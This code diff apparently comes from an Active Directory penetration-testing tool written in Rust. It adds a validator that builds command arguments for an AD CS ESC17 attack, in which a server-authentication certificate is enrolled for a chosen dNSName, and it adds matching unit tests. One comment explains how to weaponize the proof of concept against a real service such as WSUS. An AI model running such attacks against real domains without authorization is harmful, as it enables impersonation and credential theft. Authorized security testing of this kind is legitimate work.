@@ -782,6 +782,35 @@ fn validator(f: &Finding, c: &Ctx) -> Option<(String, Vec<String>, &'static str)
                 "ISSUED",
             ))
         }
+        "A-Esc17" => {
+            let ca = c.ca.clone()?; // need a known CA
+            let template = f.affected.first()?.clone();
+            let v = vec![
+                "attack".into(),
+                "esc17".into(),
+                "--host".into(),
+                c.host.clone(),
+                "--domain".into(),
+                c.domain.clone(),
+                "--user".into(),
+                c.sam_user(),
+                "--password".into(),
+                "env:ADHAMMER_GUIDED_PASSWORD".into(),
+                "--ca".into(),
+                ca,
+                "--template".into(),
+                template,
+                // Synthetic dNSName PoC — proves the server-auth enrollment; swap for a real
+                // target TLS service (e.g. wsus.<domain>) to weaponize.
+                "--dns".into(),
+                format!("esc17-poc.{}", c.realm.to_lowercase()),
+            ];
+            Some((
+                "AD CS ESC17 (enroll a server-auth cert for a chosen dNSName)".into(),
+                v,
+                "ISSUED",
+            ))
+        }
         _ => None,
     }
 }
@@ -919,7 +948,7 @@ fn proof_kind_for(f: &Finding) -> &'static str {
         "P-KerberoastAdmin" => "ticket hash",
         "P-DcsyncPath" => "replicated secret",
         "P-RbcdPath" | "P-ConstrainedDelegation" => "service ticket",
-        "A-Esc1" => "certificate",
+        "A-Esc1" | "A-Esc17" => "certificate",
         "X-LapsRead" => "password",
         "X-Esc8" => "web enrollment proof",
         _ => "proof",
@@ -928,7 +957,7 @@ fn proof_kind_for(f: &Finding) -> &'static str {
 
 fn validator_context_note(f: &Finding, c: &Ctx) -> Option<String> {
     match f.id.as_str() {
-        "A-Esc1" if c.ca.is_none() => Some("needs CA context before validation".into()),
+        "A-Esc1" | "A-Esc17" if c.ca.is_none() => Some("needs CA context before validation".into()),
         "P-DcsyncPath" => Some("requires replication rights with current bind identity".into()),
         "P-RbcdPath" | "P-ConstrainedDelegation" => {
             Some("needs a controlled account and delegation path".into())
@@ -2123,7 +2152,27 @@ mod tests {
         assert!(validator(&f("P-KerberoastAdmin", &[]), &c).is_some());
         assert!(validator(&f("P-DcsyncPath", &[]), &c).is_some());
         assert!(validator(&f("A-Esc1", &["User"]), &c).is_none()); // no CA known → no validator
+        assert!(validator(&f("A-Esc17", &["WebServer"]), &c).is_none()); // ESC17 also needs CA
         assert!(validator(&f("S-Inactive", &[]), &c).is_none());
+    }
+
+    #[test]
+    fn esc17_validator_builds_attack_when_ca_known() {
+        let c = Ctx {
+            url: "ldaps://dc:636".into(),
+            user: "administrator".into(),
+            password: "p".into(),
+            insecure: true,
+            host: "dc".into(),
+            domain: "CORP".into(),
+            realm: "CORP.LOCAL".into(),
+            kdc: "dc".into(),
+            ca: Some("CORP-CA".into()),
+        };
+        let v = validator(&f("A-Esc17", &["AdhESC17"]), &c).expect("ESC17 validator with CA");
+        assert!(v.1.contains(&"esc17".to_string()));
+        assert!(v.1.contains(&"--dns".to_string()));
+        assert!(v.1.contains(&"AdhESC17".to_string())); // template from the finding's affected
     }
 
     #[test]
